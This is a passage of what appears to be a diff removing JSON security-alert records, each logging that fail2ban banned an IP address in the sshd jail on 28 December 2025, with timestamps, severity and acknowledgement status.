-          "timestamp": "2025-12-28T21:23:27.212Z",
-          "message": "Banned 91.202.233.33 in jail sshd",
-          "source": "fail2ban"
-        }
-      ],
-      "status": "new",
-      "acknowledged": false
-    },
-    {
-      "id": "ALERT-1766956920737-cvud",
-      "timestamp": "2025-12-28T21:22:00.737Z",
-      "ruleId": "IP_BANNED",
-      "ruleName": "IP Banned by Fail2ban",
-      "severity": "medium",
-      "category": "security",
-      "eventCount": 1,
-      "sourceIPs": [
-        "150.139.215.187"
-      ],
-      "users": [],
-      "groupInfo": null,
-      "evidence": [
-        {
-          "timestamp": "2025-12-28T21:21:52.913Z",
-          "message": "Banned 150.139.215.187 in jail sshd",
-          "source": "fail2ban"
-        }
-      ],
-      "status": "new",
-      "acknowledged": false
-    },
-    {
-      "id": "ALERT-1766956380724-e0ph",
-      "timestamp": "2025-12-28T21:13:00.725Z",
-      "ruleId": "IP_BANNED",
-      "ruleName": "IP Banned by Fail2ban",
-      "severity": "medium",
-      "category": "security",
-      "eventCount": 1,
-      "sourceIPs": [
-        "80.94.93.233"
-      ],
-      "users": [],
-      "groupInfo": null,
-      "evidence": [
-        {
-          "timestamp": "2025-12-28T21:12:37.080Z",
-          "message": "Banned 80.94.93.233 in jail sshd",
-          "source": "fail2ban"
-        }
-      ],
-      "status": "new",
-      "acknowledged": false
-    },
-    {
-      "id": "ALERT-1766956350667-vjg1",
-      "timestamp": "2025-12-28T21:12:30.667Z",
-      "ruleId": "IP_BANNED",
-      "ruleName": "IP Banned by Fail2ban",
-      "severity": "medium",
-      "category": "security",
-      "eventCount": 1,
-      "sourceIPs": [
-        "45.140.17.124"
-      ],
-      "users": [],
-      "groupInfo": null,
-      "evidence": [
-        {
-          "timestamp": "2025-12-28T21:11:35.026Z",
-          "message": "Banned 45.140.17.124 in jail sshd",
-          "source": "fail2ban"
-        }
-      ],
-      "status": "new",
-      "acknowledged": false
-    },
-    {
-      "id": "ALERT-1766956290653-gog4",
-      "timestamp": "2025-12-28T21:11:30.653Z",
-      "ruleId": "IP_BANNED",
-      "ruleName": "IP Banned by Fail2ban",
-      "severity": "medium",
-      "category": "security",
-      "eventCount": 1,
-      "sourceIPs": [
-        "167.71.68.39"
-      ],
-      "users": [],
-      "groupInfo": null,
-      "evidence": [
-        {
-          "timestamp": "2025-12-28T21:11:10.762Z",
-          "message": "Banned 167.71.68.39 in jail sshd",
-          "source": "fail2ban"
-        }
-      ],
-      "status": "new",
-      "acknowledged": false
-    },
-    {
-      "id": "ALERT-1766955690661-f9xj",
-      "timestamp": "2025-12-28T21:01:30.661Z",
-      "ruleId": "IP_BANNED",
-      "ruleName": "IP Banned by Fail2ban",
-      "severity": "medium",
-      "category": "security",
-      "eventCount": 2,
-      "sourceIPs": [
-        "178.62.195.120",
-        "91.202.233.33"
-      ],
-      "users": [],
-      "groupInfo": null,
-      "evidence": [
-        {
-          "timestamp": "2025-12-28T21:01:17.360Z",
-          "message": "Banned 178.62.195.120 in jail sshd",
-          "source": "fail2ban"
-        },
-        {
-          "timestamp": "2025-12-28T21:01:03.333Z",
-          "message": "Banned 91.202.233.33 in jail sshd",
-          "source": "fail2ban"
-        }
-      ],
-      "status": "new",
-      "acknowledged": false
-    },
-    {
-      "id": "ALERT-1766955570663-lqc7",
-      "timestamp": "2025-12-28T20:59:30.663Z",
-      "ruleId": "IP_BANNED",
-      "ruleName": "IP Banned by Fail2ban",
-      "severity": "medium",
-      "category": "security",
-      "eventCount": 1,
-      "sourceIPs": [
-        "167.71.68.39"
-      ],
-      "users": [],
-      "groupInfo": null,
-      "evidence": [
-        {
-          "timestamp": "2025-12-28T20:59:24.663Z",
-          "message": "Banned 167.71.68.39 in jail sshd",
-          "source": "fail2ban"
-        }
-      ],
-      "status": "new",
-      "acknowledged": false
-    },
-    {
-      "id": "ALERT-1766955300644-7rvf",
-      "timestamp": "2025-12-28T20:55:00.644Z",
-      "ruleId": "IP_BANNED",
-      "ruleName": "IP Banned by Fail2ban",
-      "severity": "medium",
-      "category": "security",
-      "eventCount": 1,
-      "sourceIPs": [
-        "45.135.232.92"
-      ],
-      "users": [],
-      "groupInfo": null,
-      "evidence": [
-        {
-          "timestamp": "2025-12-28T20:54:01.431Z",
-          "message": "Banned 45.135.232.92 in jail sshd",
-          "source": "fail2ban"
-        }
-      ],
-      "status": "new",
-      "acknowledged": false
-    },
-    {
-      "id": "ALERT-1766955240665-6onr",
-      "timestamp": "2025-12-28T20:54:00.665Z",
-      "ruleId": "IP_BANNED",
-      "ruleName": "IP Banned by Fail2ban",
-      "severity": "medium",
-      "category": "security",
-      "eventCount": 1,
-      "sourceIPs": [
-        "204.76.203.83"
-      ],
-      "users": [],
-      "groupInfo": null,
-      "evidence": [
-        {
-          "timestamp": "2025-12-28T20:54:00.207Z",
-          "message": "Banned 204.76.203.83 in jail sshd",
-          "source": "fail2ban"
-        }
-      ],
-      "status": "new",
-      "acknowledged": false
-    },
-    {
-      "id": "ALERT-1766955120659-54rv",
-      "timestamp": "2025-12-28T20:52:00.659Z",
-      "ruleId": "IP_BANNED",
-      "ruleName": "IP Banned by Fail2ban",
-      "severity": "medium",
-      "category": "security",
-      "eventCount": 1,
-      "sourceIPs": [
-        "80.94.93.233"
-      ],
-      "users": [],
-      "groupInfo": null,
-      "evidence": [
-        {
-          "timestamp": "2025-12-28T20:51:41.504Z",
-          "message": "Banned 80.94.93.233 in jail sshd",
-          "source": "fail2ban"
-        }
-      ],
-      "status": "new",
-      "acknowledged": false
-    },
-    {
-      "id": "ALERT-1766954880669-gjbz",
-      "timestamp": "2025-12-28T20:48:00.669Z",
-      "ruleId": "IP_BANNED",
-      "ruleName": "IP Banned by Fail2ban",
-      "severity": "medium",
-      "category": "security",
-      "eventCount": 1,
-      "sourceIPs": [
-        "167.71.68.39"
-      ],
-      "users": [],
-      "groupInfo": null,
-      "evidence": [
-        {
-          "timestamp": "2025-12-28T20:47:45.373Z",
-          "message": "Banned 167.71.68.39 in jail sshd",
-          "source": "fail2ban"
-        }
-      ],
-      "status": "new",
-      "acknowledged": false
-    },
-    {
-      "id": "ALERT-1766954701935-mnm3",
-      "timestamp": "2025-12-28T20:45:01.935Z",
-      "ruleId": "IP_BANNED",
-      "ruleName": "IP Banned by Fail2ban",
-      "severity": "medium",
-      "category": "security",
-      "eventCount": 1,
-      "sourceIPs": [
-        "160.191.243.85"
-      ],
-      "users": [],
-      "groupInfo": null,
-      "evidence": [
-        {
-          "timestamp": "2025-12-28T20:45:00.609Z",
-          "message": "Banned 160.191.243.85 in jail sshd",
-          "source": "fail2ban"
-        }
-      ],
-      "status": "new",
-      "acknowledged": false
-    },
-    {
-      "id": "ALERT-1766954220560-otg0",
-      "timestamp": "2025-12-28T20:37:00.560Z",
-      "ruleId": "IP_BANNED",
-      "ruleName": "IP Banned by Fail2ban",
-      "severity": "medium",
-      "category": "security",
-      "eventCount": 1,
-      "sourceIPs": [
-        "204.76.203.83"
-      ],
-      "users": [],
-      "groupInfo": null,
-      "evidence": [
-        {
-          "timestamp": "2025-12-28T20:36:06.916Z",
-          "message": "Banned 204.76.203.83 in jail sshd",
-          "source": "fail2ban"
-        }
-      ],
-      "status": "new",
-      "acknowledged": false
-    },
-    {
-      "id": "ALERT-1766954160564-od4l",
-      "timestamp": "2025-12-28T20:36:00.564Z",
-      "ruleId": "IP_BANNED",
-      "ruleName": "IP Banned by Fail2ban",
-      "severity": "medium",
-      "category": "security",
-      "eventCount": 1,
-      "sourceIPs": [
-        "167.71.68.39"
-      ],
-      "users": [],
-      "groupInfo": null,
-      "evidence": [
-        {
-          "timestamp": "2025-12-28T20:35:58.890Z",
-          "message": "Banned 167.71.68.39 in jail sshd",
-          "source": "fail2ban"
-        }
-      ],
-      "status": "new",
-      "acknowledged": false
-    },
-    {
-      "id": "ALERT-1766954100622-xcy3",
-      "timestamp": "2025-12-28T20:35:00.622Z",
-      "ruleId": "IP_BANNED",
-      "ruleName": "IP Banned by Fail2ban",
-      "severity": "medium",
-      "category": "security",
-      "eventCount": 1,
-      "sourceIPs": [
-        "193.46.255.7"
-      ],
-      "users": [],
-      "groupInfo": null,
-      "evidence": [
-        {
-          "timestamp": "2025-12-28T20:34:48.843Z",
-          "message": "Banned 193.46.255.7 in jail sshd",
-          "source": "fail2ban"
-        }
-      ],
-      "status": "new",
-      "acknowledged": false
-    },
-    {
-      "id": "ALERT-1766953800561-krbr",
-      "timestamp": "2025-12-28T20:30:00.561Z",
-      "ruleId": "IP_BANNED",
-      "ruleName": "IP Banned by Fail2ban",
-      "severity": "medium",
-      "category": "security",
-      "eventCount": 1,
-      "sourceIPs": [
-        "36.50.177.171"
-      ],
-      "users": [],
-      "groupInfo": null,
-      "evidence": [
-        {
-          "timestamp": "2025-12-28T20:29:59.452Z",
-          "message": "Banned 36.50.177.171 in jail sshd",
-          "source": "fail2ban"
-        }
-      ],
-      "status": "new",
-      "acknowledged": false
-    },
-    {
-      "id": "ALERT-1766953500622-i204",
-      "timestamp": "2025-12-28T20:25:00.622Z",
-      "ruleId": "IP_BANNED",
-      "ruleName": "IP Banned by Fail2ban",
-      "severity": "medium",
-      "category": "security",
-      "eventCount": 1,
-      "sourceIPs": [
-        "103.164.20.29"
-      ],
-      "users": [],
-      "groupInfo": null,
-      "evidence": [
-        {
-          "timestamp": "2025-12-28T20:24:06.843Z",
-          "message": "Banned 103.164.20.29 in jail sshd",
-          "source": "fail2ban"
-        }
-      ],
-      "status": "new",
-      "acknowledged": false
-    },
-    {
-      "id": "ALERT-1766953440565-3n9v",
-      "timestamp": "2025-12-28T20:24:00.565Z",
-      "ruleId": "IP_BANNED",
-      "ruleName": "IP Banned by Fail2ban",
-      "severity": "medium",
-      "category": "security",
-      "eventCount": 1,
-      "sourceIPs": [
-        "167.71.68.39"
-      ],
-      "users": [],
-      "groupInfo": null,
-      "evidence": [
-        {
-          "timestamp": "2025-12-28T20:23:55.613Z",
-          "message": "Banned 167.71.68.39 in jail sshd",
-          "source": "fail2ban"
-        }
-      ],
-      "status": "new",
-      "acknowledged": false
-    },
-    {
-      "id": "ALERT-1766953050561-fbbs",
-      "timestamp": "2025-12-28T20:17:30.561Z",
-      "ruleId": "IP_BANNED",
-      "ruleName": "IP Banned by Fail2ban",
-      "severity": "medium",
-      "category": "security",
-      "eventCount": 1,
-      "sourceIPs": [
-        "204.76.203.83"
-      ],
-      "users": [],
-      "groupInfo": null,
-      "evidence": [
-        {
-          "timestamp": "2025-12-28T20:16:44.923Z",
-          "message": "Banned 204.76.203.83 in jail sshd",
-          "source": "fail2ban"
-        }
-      ],
-      "status": "new",
-      "acknowledged": false
-    },
-    {
-      "id": "ALERT-1766952990622-qk9w",
-      "timestamp": "2025-12-28T20:16:30.622Z",
-      "ruleId": "IP_BANNED",
-      "ruleName": "IP Banned by Fail2ban",
-      "severity": "medium",
-      "category": "security",
-      "eventCount": 1,
-      "sourceIPs": [
-        "91.202.233.33"
-      ],
-      "users": [],
-      "groupInfo": null,
-      "evidence": [
-        {
-          "timestamp": "2025-12-28T20:16:16.291Z",
-          "message": "Banned 91.202.233.33 in jail sshd",
-          "source": "fail2ban"
-        }
-      ],
-      "status": "new",
-      "acknowledged": false
-    },
-    {
-      "id": "ALERT-1766952810561-hxas",
-      "timestamp": "2025-12-28T20:13:30.561Z",
-      "ruleId": "IP_BANNED",
-      "ruleName": "IP Banned by Fail2ban",
-      "severity": "medium",
-      "category": "security",
-      "eventCount": 1,
-      "sourceIPs": [
-        "80.94.93.233"
-      ],
-      "users": [],
-      "groupInfo": null,
-      "evidence": [
-        {
-          "timestamp": "2025-12-28T20:13:14.196Z",
-          "message": "Banned 80.94.93.233 in jail sshd",
-          "source": "fail2ban"
-        }
-      ],
-      "status": "new",
-      "acknowledged": false
-    },
-    {
-      "id": "ALERT-1766952720563-puy0",
-      "timestamp": "2025-12-28T20:12:00.563Z",
-      "ruleId": "IP_BANNED",
-      "ruleName": "IP Banned by Fail2ban",
-      "severity": "medium",
-      "category": "security",
-      "eventCount": 1,
-      "sourceIPs": [
-        "167.71.68.39"
-      ],
-      "users": [],
-      "groupInfo": null,
-      "evidence": [
-        {
-          "timestamp": "2025-12-28T20:11:52.147Z",
-          "message": "Banned 167.71.68.39 in jail sshd",
-          "source": "fail2ban"
-        }
-      ],
-      "status": "new",
-      "acknowledged": false
-    },
-    {
-      "id": "ALERT-1766952630562-9jtp",
-      "timestamp": "2025-12-28T20:10:30.562Z",
-      "ruleId": "IP_BANNED",
-      "ruleName": "IP Banned by Fail2ban",
-      "severity": "medium",
-      "category": "security",
-      "eventCount": 1,
-      "sourceIPs": [
-        "62.60.131.157"
-      ],
-      "users": [],
-      "groupInfo": null,
-      "evidence": [
-        {
-          "timestamp": "2025-12-28T20:10:06.647Z",
-          "message": "Banned 62.60.131.157 in jail sshd",
-          "source": "fail2ban"
-        }
-      ],
-      "status": "new",
-      "acknowledged": false
-    },
-    {
-      "id": "ALERT-1766952060566-bp1g",
-      "timestamp": "2025-12-28T20:01:00.567Z",
-      "ruleId": "IP_BANNED",
-      "ruleName": "IP Banned by Fail2ban",
-      "severity": "medium",
-      "category": "security",
-      "eventCount": 1,
-      "sourceIPs": [
-        "167.71.68.39"
-      ],
-      "users": [],
-      "groupInfo": null,
-      "evidence": [
-        {
-          "timestamp": "2025-12-28T20:00:58.366Z",
-          "message": "Banned 167.71.68.39 in jail sshd",
-          "source": "fail2ban"
-        }
-      ],
-      "status": "new",
-      "acknowledged": false
-    },
-    {
-      "id": "ALERT-1766951491932-xpa1",
-      "timestamp": "2025-12-28T19:51:31.932Z",
-      "ruleId": "IP_BANNED",
-      "ruleName": "IP Banned by Fail2ban",
-      "severity": "medium",
-      "category": "security",
-      "eventCount": 1,
-      "sourceIPs": [
-        "193.46.255.99"
-      ],
-      "users": [],
-      "groupInfo": null,
-      "evidence": [
-        {
-          "timestamp": "2025-12-28T19:51:22.858Z",
-          "message": "Banned 193.46.255.99 in jail sshd",
-          "source": "fail2ban"
-        }
-      ],
-      "status": "new",
-      "acknowledged": false
-    },
-    {
-      "id": "ALERT-1766951340459-3iro",
-      "timestamp": "2025-12-28T19:49:00.459Z",
-      "ruleId": "IP_BANNED",
-      "ruleName": "IP Banned by Fail2ban",
-      "severity": "medium",
-      "category": "security",
-      "eventCount": 2,
-      "sourceIPs": [
-        "167.71.68.39",
-        "80.94.92.182"
-      ],
-      "users": [],
-      "groupInfo": null,
-      "evidence": [
-        {
-          "timestamp": "2025-12-28T19:49:00.184Z",
-          "message": "Banned 167.71.68.39 in jail sshd",
-          "source": "fail2ban"
-        },
-        {
-          "timestamp": "2025-12-28T19:48:46.157Z",
-          "message": "Banned 80.94.92.182 in jail sshd",
-          "source": "fail2ban"
-        }
-      ],
-      "status": "new",
-      "acknowledged": false
-    },
-    {
-      "id": "ALERT-1766950650537-h177",
-      "timestamp": "2025-12-28T19:37:30.537Z",
-      "ruleId": "IP_BANNED",
-      "ruleName": "IP Banned by Fail2ban",
-      "severity": "medium",
-      "category": "security",
-      "eventCount": 1,
-      "sourceIPs": [
-        "167.71.68.39"
-      ],
-      "users": [],
-      "groupInfo": null,
-      "evidence": [
-        {
-          "timestamp": "2025-12-28T19:37:01.129Z",
-          "message": "Banned 167.71.68.39 in jail sshd",
-          "source": "fail2ban"
-        }
-      ],
-      "status": "new",
-      "acknowledged": false
-    },
-    {
-      "id": "ALERT-1766950320525-yg4z",
-      "timestamp": "2025-12-28T19:32:00.525Z",
-      "ruleId": "IP_BANNED",
-      "ruleName": "IP Banned by Fail2ban",
-      "severity": "medium",
-      "category": "security",
-      "eventCount": 1,
-      "sourceIPs": [
-        "91.202.233.33"
-      ],
-      "users": [],
-      "groupInfo": null,
-      "evidence": [
-        {
-          "timestamp": "2025-12-28T19:31:57.119Z",
-          "message": "Banned 91.202.233.33 in jail sshd",
-          "source": "fail2ban"
-        }
-      ],
-      "status": "new",
-      "acknowledged": false
-    },
-    {
-      "id": "ALERT-1766950200532-mg6j",
-      "timestamp": "2025-12-28T19:30:00.532Z",
-      "ruleId": "IP_BANNED",
-      "ruleName": "IP Banned by Fail2ban",
-      "severity": "medium",
-      "category": "security",
-      "eventCount": 1,
-      "sourceIPs": [
-        "193.46.255.7"
-      ],
-      "users": [],
-      "groupInfo": null,
-      "evidence": [
-        {
-          "timestamp": "2025-12-28T19:29:46.849Z",
-          "message": "Banned 193.46.255.7 in jail sshd",
-          "source": "fail2ban"
-        }
-      ],
-      "status": "new",
-      "acknowledged": false
-    },
-    {
-      "id": "ALERT-1766950050527-ys18",
-      "timestamp": "2025-12-28T19:27:30.527Z",
-      "ruleId": "IP_BANNED",
-      "ruleName": "IP Banned by Fail2ban",
-      "severity": "medium",
-      "category": "security",
-      "eventCount": 1,
-      "sourceIPs": [
-        "62.60.131.157"
-      ],
-      "users": [],
-      "groupInfo": null,
-      "evidence": [
-        {
-          "timestamp": "2025-12-28T19:27:18.565Z",
-          "message": "Banned 62.60.131.157 in jail sshd",
-          "source": "fail2ban"
-        }
-      ],
-      "status": "new",
-      "acknowledged": false
-    },
-    {
-      "id": "ALERT-1766949960526-qst2",
-      "timestamp": "2025-12-28T19:26:00.526Z",
-      "ruleId": "IP_BANNED",
-      "ruleName": "IP Banned by Fail2ban",
-      "severity": "medium",
-      "category": "security",
-      "eventCount": 1,
-      "sourceIPs": [
-        "167.71.68.39"
-      ],
-      "users": [],
-      "groupInfo": null,
-      "evidence": [
-        {
-          "timestamp": "2025-12-28T19:25:31.302Z",
-          "message": "Banned 167.71.68.39 in jail sshd",
-          "source": "fail2ban"
-        }
-      ],
-      "status": "new",
-      "acknowledged": false
-    },
-    {
-      "id": "ALERT-1766949780462-y178",
-      "timestamp": "2025-12-28T19:23:00.462Z",
-      "ruleId": "IP_BANNED",
-      "ruleName": "IP Banned by Fail2ban",
-      "severity": "medium",
-      "category": "security",
-      "eventCount": 1,
-      "sourceIPs": [
-        "204.76.203.83"
-      ],
-      "users": [],
-      "groupInfo": null,
-      "evidence": [
-        {
-          "timestamp": "2025-12-28T19:22:32.377Z",
-          "message": "Banned 204.76.203.83 in jail sshd",
-          "source": "fail2ban"
-        }
-      ],
-      "status": "new",
-      "acknowledged": false
-    },
-    {
-      "id": "ALERT-1766949240465-175n",
-      "timestamp": "2025-12-28T19:14:00.465Z",
-      "ruleId": "IP_BANNED",
-      "ruleName": "IP Banned by Fail2ban",
-      "severity": "medium",
-      "category": "security",
-      "eventCount": 1,
-      "sourceIPs": [
-        "167.71.68.39"
-      ],
-      "users": [],
-      "groupInfo": null,
-      "evidence": [
-        {
-          "timestamp": "2025-12-28T19:13:50.932Z",
-          "message": "Banned 167.71.68.39 in jail sshd",
-          "source": "fail2ban"
-        }
-      ],
-      "status": "new",
-      "acknowledged": false
-    },
-    {
-      "id": "ALERT-1766948910534-tfbr",
-      "timestamp": "2025-12-28T19:08:30.534Z",
-      "ruleId": "IP_BANNED",
-      "ruleName": "IP Banned by Fail2ban",
-      "severity": "medium",
-      "category": "security",
-      "eventCount": 1,
-      "sourceIPs": [
-        "193.46.255.7"
-      ],
-      "users": [],
-      "groupInfo": null,
-      "evidence": [
-        {
-          "timestamp": "2025-12-28T19:08:25.317Z",
-          "message": "Banned 193.46.255.7 in jail sshd",
-          "source": "fail2ban"
-        }
-      ],
-      "status": "new",
-      "acknowledged": false
-    },
-    {
-      "id": "ALERT-1766948520523-49vq",
-      "timestamp": "2025-12-28T19:02:00.523Z",
-      "ruleId": "IP_BANNED",
-      "ruleName": "IP Banned by Fail2ban",
-      "severity": "medium",
-      "category": "security",
-      "eventCount": 1,
-      "sourceIPs": [
-        "204.76.203.83"
-      ],
-      "users": [],
-      "groupInfo": null,
-      "evidence": [
-        {
-          "timestamp": "2025-12-28T19:01:17.105Z",
-          "message": "Banned 204.76.203.83 in jail sshd",
-          "source": "fail2ban"
-        }
-      ],
-      "status": "new",
-      "acknowledged": false
-    },
-    {
-      "id": "ALERT-1766948460480-60ha",
-      "timestamp": "2025-12-28T19:01:00.480Z",
-      "ruleId": "IP_BANNED",
-      "ruleName": "IP Banned by Fail2ban",
-      "severity": "medium",
-      "category": "security",
-      "eventCount": 1,
-      "sourceIPs": [
-        "167.71.68.39"
-      ],
-      "users": [],
-      "groupInfo": null,
-      "evidence": [
-        {
-          "timestamp": "2025-12-28T19:00:46.471Z",
-          "message": "Banned 167.71.68.39 in jail sshd",
-          "source": "fail2ban"
-        }
-      ],
-      "status": "new",
-      "acknowledged": false
-    },
-    {
-      "id": "ALERT-1766947679936-u8qm",
-      "timestamp": "2025-12-28T18:47:59.936Z",
-      "ruleId": "IP_BANNED",
-      "ruleName": "IP Banned by Fail2ban",
-      "severity": "medium",
-      "category": "security",
-      "eventCount": 1,
-      "sourceIPs": [
-        "193.46.255.99"
-      ],
-      "users": [],
-      "groupInfo": null,
-      "evidence": [
-        {
-          "timestamp": "2025-12-28T18:47:18.798Z",
-          "message": "Banned 193.46.255.99 in jail sshd",
-          "source": "fail2ban"
-        }
-      ],
-      "status": "new",
-      "acknowledged": false
-    },
-    {
-      "id": "ALERT-1766947619933-d0vu",
-      "timestamp": "2025-12-28T18:46:59.933Z",
-      "ruleId": "IP_BANNED",
-      "ruleName": "IP Banned by Fail2ban",
-      "severity": "medium",
-      "category": "security",
-      "eventCount": 1,
-      "sourceIPs": [
-        "167.71.68.39"
-      ],
-      "users": [],
-      "groupInfo": null,
-      "evidence": [
-        {
-          "timestamp": "2025-12-28T18:46:36.759Z",
-          "message": "Banned 167.71.68.39 in jail sshd",
-          "source": "fail2ban"
-        }
-      ],
-      "status": "new",
-      "acknowledged": false
-    },
-    {
-      "id": "ALERT-1766947559860-yx34",
-      "timestamp": "2025-12-28T18:45:59.860Z",
-      "ruleId": "IP_BANNED",
-      "ruleName": "IP Banned by Fail2ban",
-      "severity": "medium",
-      "category": "security",
-      "eventCount": 1,
-      "sourceIPs": [
-        "204.76.203.83"
-      ],
-      "users": [],
-      "groupInfo": null,
-      "evidence": [
-        {
-          "timestamp": "2025-12-28T18:45:37.513Z",
-          "message": "Banned 204.76.203.83 in jail sshd",
-          "source": "fail2ban"
-        }
-      ],
-      "status": "new",
-      "acknowledged": false
-    },
-    {
-      "id": "ALERT-1766947469864-iaru",
-      "timestamp": "2025-12-28T18:44:29.864Z",
-      "ruleId": "IP_BANNED",
-      "ruleName": "IP Banned by Fail2ban",
-      "severity": "medium",
-      "category": "security",
-      "eventCount": 1,
-      "sourceIPs": [
-        "62.60.131.157"
-      ],
-      "users": [],
-      "groupInfo": null,
-      "evidence": [
-        {
-          "timestamp": "2025-12-28T18:44:12.259Z",
-          "message": "Banned 62.60.131.157 in jail sshd",
-          "source": "fail2ban"
-        }
-      ],
-      "status": "new",
-      "acknowledged": false
-    },
-    {
-      "id": "ALERT-1766946749864-g6m8",
-      "timestamp": "2025-12-28T18:32:29.864Z",
-      "ruleId": "IP_BANNED",
-      "ruleName": "IP Banned by Fail2ban",
-      "severity": "medium",
-      "category": "security",
-      "eventCount": 1,
-      "sourceIPs": [
-        "45.135.232.92"
-      ],
-      "users": [],
-      "groupInfo": null,
-      "evidence": [
-        {
-          "timestamp": "2025-12-28T18:32:11.379Z",
-          "message": "Banned 45.135.232.92 in jail sshd",
-          "source": "fail2ban"
-        }
-      ],
-      "status": "new",
-      "acknowledged": false
-    },
-    {
-      "id": "ALERT-1766946629936-b1bi",
-      "timestamp": "2025-12-28T18:30:29.936Z",
-      "ruleId": "IP_BANNED",
-      "ruleName": "IP Banned by Fail2ban",
-      "severity": "medium",
-      "category": "security",
-      "eventCount": 1,
-      "sourceIPs": [
-        "210.187.65.114"
-      ],
-      "users": [],
-      "groupInfo": null,
-      "evidence": [
-        {
-          "timestamp": "2025-12-28T18:30:06.114Z",
-          "message": "Banned 210.187.65.114 in jail sshd",
-          "source": "fail2ban"
-        }
-      ],
-      "status": "new",
-      "acknowledged": false
-    },
-    {
-      "id": "ALERT-1766946359864-4k2x",
-      "timestamp": "2025-12-28T18:25:59.864Z",
-      "ruleId": "IP_BANNED",
-      "ruleName": "IP Banned by Fail2ban",
-      "severity": "medium",
-      "category": "security",
-      "eventCount": 1,
-      "sourceIPs": [
-        "193.46.255.244"
-      ],
-      "users": [],
-      "groupInfo": null,
-      "evidence": [
-        {
-          "timestamp": "2025-12-28T18:25:50.763Z",
-          "message": "Banned 193.46.255.244 in jail sshd",
-          "source": "fail2ban"
-        }
-      ],
-      "status": "new",
-      "acknowledged": false
-    },
-    {
-      "id": "ALERT-1766946209858-63w5",
-      "timestamp": "2025-12-28T18:23:29.858Z",
-      "ruleId": "IP_BANNED",
-      "ruleName": "IP Banned by Fail2ban",
-      "severity": "medium",
-      "category": "security",
-      "eventCount": 2,
-      "sourceIPs": [
-        "204.76.203.83",
-        "167.71.9.240"
-      ],
-      "users": [],
-      "groupInfo": null,
-      "evidence": [
-        {
-          "timestamp": "2025-12-28T18:23:26.685Z",
-          "message": "Banned 204.76.203.83 in jail sshd",
-          "source": "fail2ban"
-        },
-        {
-          "timestamp": "2025-12-28T18:23:17.460Z",
-          "message": "Banned 167.71.9.240 in jail sshd",
-          "source": "fail2ban"
-        }
-      ],
-      "status": "new",
-      "acknowledged": false
-    },
-    {
-      "id": "ALERT-1766945969864-9wfw",
-      "timestamp": "2025-12-28T18:19:29.864Z",
-      "ruleId": "IP_BANNED",
-      "ruleName": "IP Banned by Fail2ban",
-      "severity": "medium",
-      "category": "security",
-      "eventCount": 1,
-      "sourceIPs": [
-        "176.117.107.232"
-      ],
-      "users": [],
-      "groupInfo": null,
-      "evidence": [
-        {
-          "timestamp": "2025-12-28T18:19:25.840Z",
-          "message": "Banned 176.117.107.232 in jail sshd",
-          "source": "fail2ban"
-        }
-      ],
-      "status": "new",
-      "acknowledged": false
-    },
-    {
-      "id": "ALERT-1766945579860-jpl8",
-      "timestamp": "2025-12-28T18:12:59.860Z",
-      "ruleId": "IP_BANNED",
-      "ruleName": "IP Banned by Fail2ban",
-      "severity": "medium",
-      "category": "security",
-      "eventCount": 2,
-      "sourceIPs": [
-        "167.71.9.240",
-        "27.79.46.226"
-      ],
-      "users": [],
-      "groupInfo": null,
-      "evidence": [
-        {
-          "timestamp": "2025-12-28T18:12:21.617Z",
-          "message": "Banned 167.71.9.240 in jail sshd",
-          "source": "fail2ban"
-        },
-        {
-          "timestamp": "2025-12-28T18:12:01.587Z",
-          "message": "Banned 27.79.46.226 in jail sshd",
-          "source": "fail2ban"
-        }
-      ],
-      "status": "new",
-      "acknowledged": false
-    },
-    {
-      "id": "ALERT-1766945519858-hi23",
-      "timestamp": "2025-12-28T18:11:59.858Z",
-      "ruleId": "IP_BANNED",
-      "ruleName": "IP Banned by Fail2ban",
-      "severity": "medium",
-      "category": "security",
-      "eventCount": 1,
-      "sourceIPs": [
-        "27.79.45.58"
-      ],
-      "users": [],
-      "groupInfo": null,
-      "evidence": [
-        {
-          "timestamp": "2025-12-28T18:11:50.965Z",
-          "message": "Banned 27.79.45.58 in jail sshd",
-          "source": "fail2ban"
-        }
-      ],
-      "status": "new",
-      "acknowledged": false
-    },
-    {
-      "id": "ALERT-1766945099022-dq9h",
-      "timestamp": "2025-12-28T18:04:59.023Z",
-      "ruleId": "IP_BANNED",
-      "ruleName": "IP Banned by Fail2ban",
-      "severity": "medium",
-      "category": "security",
-      "eventCount": 1,
-      "sourceIPs": [
-        "80.94.93.119"
-      ],
-      "users": [],
-      "groupInfo": null,
-      "evidence": [
-        {
-          "timestamp": "2025-12-28T18:04:34.301Z",
-          "message": "Banned 80.94.93.119 in jail sshd",
-          "source": "fail2ban"
-        }
-      ],
-      "status": "new",
-      "acknowledged": false
-    },
-    {
-      "id": "ALERT-1766944918960-3xej",
-      "timestamp": "2025-12-28T18:01:58.960Z",
-      "ruleId": "IP_BANNED",
-      "ruleName": "IP Banned by Fail2ban",
-      "severity": "medium",
-      "category": "security",
-      "eventCount": 1,
-      "sourceIPs": [
-        "167.71.9.240"
-      ],
-      "users": [],
-      "groupInfo": null,
-      "evidence": [
-        {
-          "timestamp": "2025-12-28T18:01:01.558Z",
-          "message": "Banned 167.71.9.240 in jail sshd",
-          "source": "fail2ban"
-        }
-      ],
-      "status": "new",
-      "acknowledged": false
-    },
-    {
-      "id": "ALERT-1766944858958-frb9",
-      "timestamp": "2025-12-28T18:00:58.958Z",
-      "ruleId": "IP_BANNED",
-      "ruleName": "IP Banned by Fail2ban",
-      "severity": "medium",
-      "category": "security",
-      "eventCount": 1,
-      "sourceIPs": [
-        "62.60.131.157"
-      ],
-      "users": [],
-      "groupInfo": null,
-      "evidence": [
-        {
-          "timestamp": "2025-12-28T18:00:32.913Z",
-          "message": "Banned 62.60.131.157 in jail sshd",
-          "source": "fail2ban"
-        }
-      ],
-      "status": "new",
-      "acknowledged": false
-    },
-    {
-      "id": "ALERT-1766944319037-qze3",
-      "timestamp": "2025-12-28T17:51:59.037Z",
-      "ruleId": "IP_BANNED",
-      "ruleName": "IP Banned by Fail2ban",
-      "severity": "medium",
-      "category": "security",
-      "eventCount": 1,
-      "sourceIPs": [
-        "103.164.20.29"
-      ],
-      "users": [],
-      "groupInfo": null,
-      "evidence": [
-        {
-          "timestamp": "2025-12-28T17:51:38.708Z",
-          "message": "Banned 103.164.20.29 in jail sshd",
-          "source": "fail2ban"
-        }
-      ],
-      "status": "new",
-      "acknowledged": false
-    },
-    {
-      "id": "ALERT-1766944228967-vjy6",
-      "timestamp": "2025-12-28T17:50:28.967Z",
-      "ruleId": "IP_BANNED",
-      "ruleName": "IP Banned by Fail2ban",
-      "severity": "medium",
-      "category": "security",
-      "eventCount": 1,
-      "sourceIPs": [
-        "167.71.9.240"
-      ],
-      "users": [],
-      "groupInfo": null,
-      "evidence": [
